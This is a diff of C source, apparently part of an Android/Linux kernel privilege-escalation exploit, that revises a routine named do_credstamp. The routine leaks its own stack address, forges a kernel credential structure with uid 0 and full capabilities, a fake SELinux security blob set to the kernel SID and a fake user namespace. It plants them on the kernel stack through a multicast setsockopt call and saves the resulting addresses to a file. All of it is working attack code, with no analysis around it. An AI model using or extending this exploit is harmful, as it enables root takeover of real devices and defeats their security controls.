@@ -2432,49 +2432,46 @@ static int do_credstamp(void)
     leak_own_stack();
     if (!g_stack_base) { printf("[credstamp] stack leak failed\n"); return 1; }
     memset(buf, 0, sizeof buf);
-    /* 组/源地址等必填字段（拷贝先于校验，返回什么错误都不影响涂层） */
-    memcpy(buf + 0, &itf, 4);
-    memcpy(buf + 8, &af, 2);
-    *(uint32_t *)(buf + 0x0c) = htonl(0xEFFF0001UL);
-    memcpy(buf + 0x88, &af, 2);
-    *(uint32_t *)(buf + 0x8c) = htonl(0x7f000001UL);
-    /* ---- fake cred 放在 buf+0x40 ---- */
+    /* ---- 全新布局（A246）：cred@0x00(128B) / blob@0x80 / fake user_ns@0x88(uid_map@gid_map)
+     *      全部自控 ⇒ **不再需要任何读** ---- */
     {
-        unsigned char *c = buf + 0x40;
-        *(uint32_t *)(c + 0x00) = 0x400;         /* usage */
-        *(uint32_t *)(c + 0x04) = 0;             /* uid  */
-        *(uint32_t *)(c + 0x08) = 0;             /* gid  */
-        *(uint32_t *)(c + 0x0c) = 0;             /* suid */
-        *(uint32_t *)(c + 0x10) = 0;             /* sgid */
-        *(uint32_t *)(c + 0x14) = 0;             /* euid */
-        *(uint32_t *)(c + 0x18) = 0;             /* egid */
-        *(uint32_t *)(c + 0x1c) = 0;             /* fsuid*/
-        *(uint32_t *)(c + 0x20) = 0;             /* fsgid*/
-        *(uint32_t *)(c + 0x24) = 0;             /* securebits */
+        unsigned char *c = buf + 0x00;
+        *(uint32_t *)(c + 0x00) = 0x400;              /* usage */
+        *(uint32_t *)(c + 0x30) = 0x3ffffffffffULL & 0xffffffff;   /* cap_permitted 低 */
         *(uint64_t *)(c + 0x30) = 0x3ffffffffffULL;   /* cap_permitted */
         *(uint64_t *)(c + 0x38) = 0x3ffffffffffULL;   /* cap_effective */
         *(uint64_t *)(c + 0x40) = 0x3ffffffffffULL;   /* cap_bset      */
-        *(uint64_t *)(c + 0x60) = user;
-        *(uint64_t *)(c + 0x68) = user_ns;
-        *(uint64_t *)(c + 0x70) = grp;
-        *(uint64_t *)(c + 0x78) = security;
+        *(uint64_t *)(c + 0x68) = g_stack_base + 0x3c60 + 0x88;    /* user_ns -> fake */
+        *(uint64_t *)(c + 0x78) = g_stack_base + 0x3c60 + 0x80;    /* security -> blob */
     }
-    /* 假 security blob：sid=1(SECINITSID_KERNEL) 放 buf+0xd0 */
-    *(uint32_t *)(buf + 0xd0) = 1;               /* osid */
-    *(uint32_t *)(buf + 0xd4) = 1;               /* sid  */
+    *(uint32_t *)(buf + 0x80) = 1;                    /* blob.osid */
+    *(uint32_t *)(buf + 0x84) = 1;                    /* blob.sid  = SECINITSID_KERNEL */
+    {   /* fake struct user_namespace @0x88：identity maps（uid_map@+0, gid_map@+0x40） */
+        unsigned char *ns = buf + 0x88;
+        /* uid_map: nr_extents=1, extent[0]={first=0,lower_first=0,count=1} */
+        *(uint32_t *)(ns + 0x00) = 1;
+        *(uint32_t *)(ns + 0x04) = 0;
+        *(uint32_t *)(ns + 0x08) = 0;
+        *(uint32_t *)(ns + 0x0c) = 1;
+        /* gid_map 同理（ns+0x40） */
+        *(uint32_t *)(ns + 0x40) = 1;
+        *(uint32_t *)(ns + 0x44) = 0;
+        *(uint32_t *)(ns + 0x48) = 0;
+        *(uint32_t *)(ns + 0x4c) = 1;
+    }
     s = socket(AF_INET, SOCK_DGRAM, 0);
     errno = 0;
     r = setsockopt(s, IPPROTO_IP, 46 /* MCAST_JOIN_SOURCE_GROUP */, buf, 264);
     printf("[credstamp] base=%#llx cred_addr=%#llx blob=%#llx ret=%d errno=%d\n",
            (unsigned long long)g_stack_base,
-           (unsigned long long)(g_stack_base + 0x3c60 + 0x40),
-           (unsigned long long)(g_stack_base + 0x3c60 + 0xd0), r, errno);
+           (unsigned long long)(g_stack_base + 0x3c60 + 0x00),
+           (unsigned long long)(g_stack_base + 0x3c60 + 0x80), r, errno);
     fflush(stdout);
     {   /* 把地址落盘，供 main 进程读取 */
         int f = open("/data/local/tmp/gl_cred_addr", O_WRONLY|O_CREAT|O_TRUNC, 0644);
         if (f >= 0) { char b[64]; int n = snprintf(b, sizeof b, "%llx %llx\n",
-                          (unsigned long long)(g_stack_base + 0x3c60 + 0x40),
-                          (unsigned long long)(g_stack_base + 0x3c60 + 0xd0));
+                          (unsigned long long)(g_stack_base + 0x3c60 + 0x00),
+                          (unsigned long long)(g_stack_base + 0x3c60 + 0x80));
                       if (write(f, b, n) > 0) fsync(f); close(f); }
     }
     for (;;) __asm__ __volatile__("yield" ::: "memory");   /* 纯用户态自旋 */
